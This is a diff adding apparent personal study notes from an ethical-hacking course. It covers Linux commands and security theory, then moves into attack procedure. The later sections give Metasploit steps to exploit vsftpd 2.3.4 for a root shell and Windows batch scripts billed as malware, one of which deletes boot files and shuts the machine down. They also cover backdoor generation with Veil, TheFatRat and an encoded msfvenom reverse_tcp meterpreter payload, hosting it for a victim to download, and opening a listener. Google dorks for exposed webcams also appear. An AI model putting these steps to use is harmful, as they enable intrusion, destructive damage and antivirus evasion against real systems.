@@ -1,0 +1,716 @@
+-----------------File/directory management------------
+	cp = copy file
+	mv = move or rename
+	rm = remove file / empty directory
+		[] rm filename.exe
+		[] rm *
+		[] rm *.jpg 
+	mkdir = make directory (folder)
+		[]mkdir folder_name
+		[] mkdir "folder name"
+	rm -r lsvely delete
+		[] rm -r test_folder
+	rm -rf (remove forcefully)
+		[] rm -rf directory name
+	
+
+-------------------Creator-------------------------
+	touch:
+	[] touch filename.txt
+	[] touch file1.txt file2.txt
+	[] touch test{1..10}.txt
+	echo: 
+	[] echo "hello this is text file" > test.txt
+	nano: 
+	[] nano filename.txt
+		type your message, texts 
+		() ctrl + o  then enter key = save
+		() Ctrl + x = close nano
+	vim:
+	[] vim vimfile.txt
+		[] i = for insert mode
+		[] write your text 
+		[] Esc = exit from insert mode
+		[] :wq = save and quite 
+		[] cat vimfile.txt 
+		
+	cat:
+	[] show text.
+
+
+-----------------------------------------------
+
+	cp = copy file
+	[] CP filename /home/kali/test
+	
+	gunzip: 
+	[] gunzip xxxxxxxxx.gz	
+	
+	cat: word line count: 
+	cat xxxxxx.txt | wc -lcd
+	
+--------------------------------------------------
+
+
+	Theory parts: 
+	
+	- Types of Hacker:
+		1. White hat hacker - Security / Defender 
+		2. Blackhat - Attacker / bad hacker 
+		3. Greyhat -- Both / in-between white and black
+		4. Script kiddies - Unknown / flowing steps from youtube or any sources. 
+		5. State sponsored = One country to another country hacking 
+		6. Suicidal Hacker = Kinds of suicide but they kills other too
+		7. Hacktivist = Voice for good or bad propose  
+		
+	- Teams
+		1. Red Team
+		2. Blue Team
+		3. Purple Team
+		4. White Team
+
+--------------------------------------------------------
+Information Security: 
+	
+	- Protecting information and it's resources from unauthorized access , theft, attacks and damage. 
+
+Elements of Information Security: 
+---------------------------------------
+
+C - Confidentiality (Encrypted)
+I - Integrity (Hashes) 
+A - Availability (Make available , Backup)
+A - Authentication (Identity)
+A - Authorization (Permission / Privilege)
+Non-Repudiation ( guaranteed) 
+
+------------------------------------------
+
+
+Basic Terminologies: 
+
+
+- Vulnerability: weakness / Flaws around your target.
+- Exploit: Taking advantage of vulnerability   
+- Payload: Data that supports exploit 
+- Asset : Physical (Laptop, Logical (Information/Data)
+- Asset value : You decide you asset  based on your asset value 
+- Attack/Hack : Motivation + Vuln. + Method
+- Hack value : Attacker decide your assets based on their asset value
+- Risk - (Physical) Probability of happening something
+- Threat - Alters the asset value
+- Bot/zombie : C & C system or infected machine 
+- Bot-net : a group of infected computers that are secretly controlled by one attacker
+- Adversary: Attacker or a group who hacked your system. 
+- Trojan : Backdoor access / virus
+- Cleaner/wiper : Tool that erase every data, logs.
+- Daisy Chaining : Hacking computer network step-by-step through other computer . Pc A --> B ---> C ---> D (target)
+- PII : Personal Identifiable information.
+- Doxing : Making  public your identity
+- Zero Day Attack : First time Disclosed vulnerability, attack,  of a particular system , computer.
+----------------------------------------------------------------------------
+
+
+Type of Testing 
+
+	- Blackbox - Unknown target 	
+	- Whitebox - Known / friendly target
+	- Greybox - 50% known / 50% unknown testing. 
+
+-------------------------------------------------------------------------
+
+Hacking Methodologies: 
+	
+	- Information Gathering / Recon. Reconnaissance / Footprint
+	- Scanning 
+	- Enumeration
+	- System hacking
+	- Covering The Tracks 
+
+----------------------------------------------------------------------
+
+Classification of Attack: 
+
+	- Passive Attack: Eavesdropping, Sniffing 
+	- Active Attack: D-DOS, XSS, SQL 
+	- Close-In Attack: Social Engineering Attacks, Eavesdropping, Shoulder Surfing. 
+	- Insider Attack: Theft, S.E....
+	- Distribution Attack: Delivering pre-compromised devices.
+
+-----------------------------------------------------------------------
+Impacts of Hack!!!
+	- Reputational Impact
+	- Operational Impact
+	- Financial Impact
+	- Legal Impact
+
+
+------------------------------------------------------------------------
+
+Footprinting : Collecting information about your target. 
+
+	-Target may: people, Organizations (company, office) 
+
+
+
+
+Organization 			Network 			System 
+
+- Location			- Web(domain,/sub-domain	- OS
+- Contact info			- IP Address			- MAC Address 
+- Physical security		- DNS records services		- Port No. 
+- Background of a org. 		- Network Topology 		- Credentials (passwords)
+- Supply chain 			- Public Email address		- Apps
+- News articles, press release	- 
+- Employee Details 
+
+
+
+-----Web tools for Recon. ------------------
+
+- https://sitereport.netcraft.com/?url=
+- who is
+- urlscan.io
+- sslhopper.com
+- crt.sh
+- OSINT Framework 
+
+------People Search Engine----------------
+
+- spokeo - US
+- truthfinder - us
+- pipl - us,  uk, aus.
+- intelius
+
+
+----
+
+--
+
+
+------ Search Engine:-------------------------
+
+	Google, Bing, Yoahoo, DuckDUckgo, Baidu(chaina) Yandex(Russia)
+
+
+Google Dorking: 
+
+
+- inurl: 
+- intitle: 
+- intext: 
+
+-allinurl: 
+-allintitle
+-allintext: 
+- site: 
+
+- filetype: 
+- define: 
+- related: 
+- Link:
+- indexof:
+
+---GHDB Google Hacking Database-------
+	intitle:"webcamxp 5" intext: "live stream"
+	intitle:"IP Webcam" inurl:"/greet.html"
+	intitle:"webcam" inurl:login
+	intitle:"WEBCAM 7 " -inurl:/admin.html
+
+
+
+-------- Full Forms -----------------
+
+- SSL = Secure Sockets layer
+- TSL = Transport layer security 
+- PING = Packet Internet groper
+- TTL = Time to live 
+- ISP = Internet service provide
+- ICMP = Internet Control Message protocol 
+- CIDR = Classless  inter-domain Routing 
+- OSI =  Open system interconnection
+- TCP = Transmission Control Protocol 
+- UDP = User Datagram Protocol 
+- IP = Internet Protocol 
+- Mac = Media Access Control 
+- NIC = Network interface card 
+- MTU = Maximum Transmission Unit
+- ARP = Address Resolution Protocol (Physical address) 
+
+-----------------------------------------
+
+IP Configration
+
+   OS       command
+- windows = ipconfig
+- Linux = ifconfig
+
+- ifconfig = Show ip and Mac Address
+ 	example of mac = aa:11:22:33:bb:00 (physical address
+	example of IP = 192.168.88.123 (Logical address)
+	
+- ip ad 
+
+- arp-scan IPaddress/24
+
+-----Web application IP finder-----------
+
+	nslookup eljeenalawati.com.np
+	dig google.com
+	whois google.com
+-----------------------------------------
+Check tools is install or not: 
+apt list toolname 
+
+ apt install toolname 
+ apt remove tool_name (Only uninstall but some logs may keeps)
+ apt purge Tool_Name (Uninstall and delete)
+ 
+ Stope running tool = Ctrl + C or type Exit
+ 
+ ----------------------------------------
+
+==========User add==============
+
+useradd username (test)
+passwd username (test)
+(new password eg: abcd123)
+cat /etc/passwd = list users
+
+Permission change : 
+
+	chmod +x filename.exe (user)
+	chmod +7 filename.exe (User)
+	chmod +777 filename.exe (user, User group, Other users)
+	
+Download file: eg. .jpg, .png, .pdf
+wget paste URL 
+	
+-----------How to hide your machine from internet----------
+-----------Be an Anonymous---------------------------------
+
+	- Change mac address
+	- Use VPN (trusted vpn Only)
+	- Use Tor Browser
+
+- apt install macchanger -y
+	macchanger -h
+	macchanger -r eth0
+
+- apt install tor -y or 
+	download from google 
+	Unzip from GUI
+	then lunch directly. 
+----------------------------------------------
+	
+=====Web application Info. Gather============
+
+	theHarvester (overall information about target)
+	Spiderfoot ( -----")
+	subfinder (Sub domain gathering)
+	amass (sub domain gather)
+
+- git clone [paste url]
+
+ theHarvester:
+ 
+  	COnfiture API:
+  	locate theHarvester
+  	cd /etc/theHarvester
+ 
+ ------ System hacking steps-------
+ Check whether the target is live or not. 
+ 	-ping		|
+ 	-browser	| Information Gathering 
+ 	-traceroute	|
+ 	-arp-scan	|
+ 	
+Scanning:
+	-nmap target_ipaddress/domain
+ 		-findout open ports
+ 	
+ 	more useful commands: 
+ 	0 nmap ip_address -v = Verbosity
+ 	1		-p = particular port
+ 	2		-sV = Service Version
+ 	3		-O = Operating system
+ 	4 		-A = Aggressive scan
+ 	5. 		-sC = Nmap script
+ 	
+ 	
+ 	
+	- Enumeration
+ 
+
+------------------------------------------------- 
+Attacker and target machine on 
+
+ip ad = show your ip address
+
+arp-scan your ip/24
+ -(list connected device's ip addr)
+ -(Copy your target ip address)
+ 
+nmap target IP -sV
+
+21/tcp   open  ftp         vsftpd 2.3.4
+
+-------------------------------------------------------
+
+ msfconsol
+ 
+	--> search vsftpd
+	--> use 1 
+	---> show options
+	--> set RHOSTS [target IP]
+	--> set LHOST [Attacker IP]
+	--> test ---------100% 
+	---> run or exploit
+--------------------------------------------------
+
+ meterprater >
+ 	shell
+ 	- whoami = root
+ 	
+ 	-ls 
+ 	- cd /home/
+ 	- 
+
+
+
+
+
+
+!!! if (meterpreter >) ------> root (shell)
+	(root) ----> meterpreter (Ctrl+c) 
+
+
+---------------------------------------------------
+
+Password Attack: 
+
+	1) Guessing (Address, Releatives, Numbers, Equeipement)
+	2) Stealing (Stealing from devices, Shoulder surfing)
+	3) Dictionary (like Users: Arun, Barun, Carun, Pass word)
+	4) Burte-Force (Hit and trail)
+	5) Hybrid (Random)
+	6) Rainbow Table(Hases) (Decrypt, Encrypt)
+	-
+--------------------------------------------------------
+--
+TCP Connection: 
+
+	SYN - Synchronization  (3 Way handshake process)
+	ACK - Acknowledgement  ((3 Way handshake process)
+	FIN - Finish (4 Way handshake process)
+	RST - Reset
+	PSH - Push
+	URG - Urg
+
+-------------------------------------------------------
+
+	CVE = Common Vulnerablities and Exposures
+		
+		- Vulnerablities, bugs, exploits
+	
+--------------------------------------------------------
+	
+	CVSS = Comman Vulnerablities scoring system
+	
+		- scoring system (harm ful or normal (
+			- 0.1 - 3.9 = Low
+			- 4.0 - 6.9 = Medium 
+			- 7.0 - 8.9 = High
+			- 9.0 - 10.0 = Critical Vulnerablity 
+			
+--------------------------------------------------------
+
+
+=====Social Engineering=========================
+
+	Social Engineering (Psychological manipulation of human or technique of convensing) 
+	
+	
+	- Ways of Soc.Eng. 
+		1. Physical 
+		2. By Phone 
+		3. Computer
+		
+	- Types of S.E attacks: 
+	
+		1. Honeytrap 
+		2. Tailgating 
+		3. Phishing
+		4. Vishing
+		5. Smishing 
+		
+		
+----- Malware: -------------------
+
+	- Malicious softwares: 
+		
+		- Ransomeware 
+		- Virus (Vital Information Resorces under siege) (Affacts Single computer )
+		- Worm (It can infects multiple computers)
+		- Trojan (it gave us Reverse tcp, meterpreter access )
+		- Logic Bomb (Kinds of automatomation )
+		- Key-Logger (It records key stroke)
+		- Spywares (Capturing any browser's history)
+		- Cleaner / wipers (Logs delete, or deletes all data)
+		- Wrapper/Encoders (Security bypass technique, wrapping with extra fake layer)
+		- Adware (Bad ads, technique to redict toward infected link)
+		- Rootkits (Damage to the OS, Windows file management)
+		
+		
+	- Types of Virus:  = (Vital Information Resorces under siege)
+		
+		- Macro Virus (To infect any MS Office products like word, Excel,etc)
+		- Multipartite Virus (Boot records delet, load)
+		- File Extension virus (extension siege eg, .txt, .bmp)
+		- Polymorphic Virus (
+		- Metamorphic Virus (
+		
+		
+====Simple malware writing================
+		
+		
+		
+		start notepad
+		start mspaint
+		start cmd
+		start calculator
+		
+		
+	- (Save as .bat)
+	
+	
+	@echo off 
+	:dir 
+	md %random%
+	goto loop
+	
+	
+	assoc.abc=hack
+	ftype hack=notepad.exe
+	
+	
+	rootkits :
+	@echo off
+	cd\
+	c:
+	attrib -h -r -s bootmgr
+	del bootmanager
+
+	shutdown /s /t 0
+	
+---------------------------------------
+ 
+ 	loop: 
+ 	
+ 		:test
+		start notepad
+		start mspaint
+		start cmd
+		start calculator	
+		goto test	
+		
+		
+- (Save as .bat)
+		
+		
+		
+		
+		
+		
+		
+		
+		
+	Tools: 
+	
+		1. msfvenom 
+		2. msfconsole
+		3. Veil-Framework
+		4. TheFatRat
+		5. Empire
+		
+---------------------------------------------------------------------------	
+================Install: Veil=================
+		
+		git clone https://github.com/Veil-Framework/Veil.git
+		cd Veil/
+		./config/setup.sh --force --silent
+		
+		sudo apt update --fix-missing
+		
+		sudo apt update
+		sudo apt install wine -y
+		Wine first time setup
+		winecfg
+
+		👉 यसले:
+
+		~/.wine directory create गर्छ
+		basic Windows environment बनाउँछ
+		
+		-=== to fix ==
+		sudo apt update
+		sudo apt install python3-pycryptodome -y
+
+----------------------------------------------
+		create virtual environment for python
+		
+		# Create a virtual environment
+		python3 -m venv ~/veil-env
+
+		# Activate it
+		source ~/veil-env/bin/activate
+
+		# Install dependencies inside venv
+		pip install pycryptodome
+
+		# Run Veil inside this environment
+		python ~/Downloads/git/Veil/Veil.py
+		
+		option :
+		sudo apt install pipx
+		pipx install pycryptodome
+				
+-----------------------------------------------------------------------------
+
+=================Install: TheFatRat====================
+		git clone https://github.com/Screetsec/TheFatRat.git
+		cd TheFatRat
+		chmod +x setup.sh && ./setup.sh
+		
+	------------------------
+	
+	
+	sudo apt-get purge apg atop bmon libcrypt-dev libtss2-fapi1t64 libvdpau-va-gl1 -y
+	sudo apt-get autoremove -y
+	sudo apt-get install -f -y
+	sudo apt update && sudo apt upgrade -y
+	
+	then run fatrat setup
+	
+	
+	
+====== Creat malware using VEIL==============
+
+
+	1. ---> veil
+Available Tools:
+
+        1)      Evasion
+        2)      Ordnance
+2. ---> use 1 
+
+2. ---> list 1 
+2. ---> use  15
+2. ---> set LHost
+	set LPORT
+	set PROCESSOR 1
+	set SLEEP 6
+2. --->  generate
+2. ---> name
+-------------------------------------------------
+Make directory: 
+	/var/www/html
+	mkdir download
+
+ -----------------------------------------------
+ copy your backdoor to /var/www/html/download
+ 
+ cp  /var/lib/veil/output/compile/xxxxx.exe /var/www/html/download
+ 
+ -----------------------------------------------
+   -----Public your kali server--------------
+	
+	service apache2 start
+
+go to Target machine and download virus fro your kali ip addr [192.168.xx.xxx/download
+	run 
+------------------------------------------
+
+make listner:
+
+	msfconsole -r paste.rc file from veil
+	
+	(ctrl) if loading only 
+--->  sessions
+--->  sessions -i 1 
+---> shell
+--->  sysinfo
+--->  help
+
+	
+	
+	msf exploit(multi/handler) > sessions -i 1
+	
+	
+	background
+	
+	sessions
+	....
+	
+
+================TheFatRat====================
+	
+	
+	--> fatrat
+	--> [1] (create backdoor with msfvenom)
+	--> [2]  WINDOWS >> FatRat.exe
+	--> set LHOST : 192.....
+	--> set LPORT : 5555
+	---> file name: runme
+	---> choose payload: [ 2 ] windows/shell/reverse_tcp 
+	location is (/root/Fatrat_Generated/newmal.exe)
+	
+==========msfvenom=========================
+go to your correct path eg. /home/kali/Downloads/msfvenom
+
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.88.133 LPORT=4444 -e x86 -i 5 -f exe -o test.exe
+
+-------------------------------------------------
+
+
+==========Social Engineering tool====================
+
+
+-->
+
+
+========pandoc===============
+(convertoor) 
+
+---> apt install pandoc--------
+
+
+	maw.Pdf location if email not setn!
+	
+	/root/.set/
+	
+--------------------------------------------------------
+
+Web Application Hacking 
+-----------------------
+
+Injections
+-----------
+SQL (Structured Based Query Language) Injection
+Condition: 
+	variable = number
+	login=1
+	item=1
+	
+.............'
+
+
+
+XSS (Cross site scripting)
+
+
+Burte force attack
+
+DDOS
+
+MITM
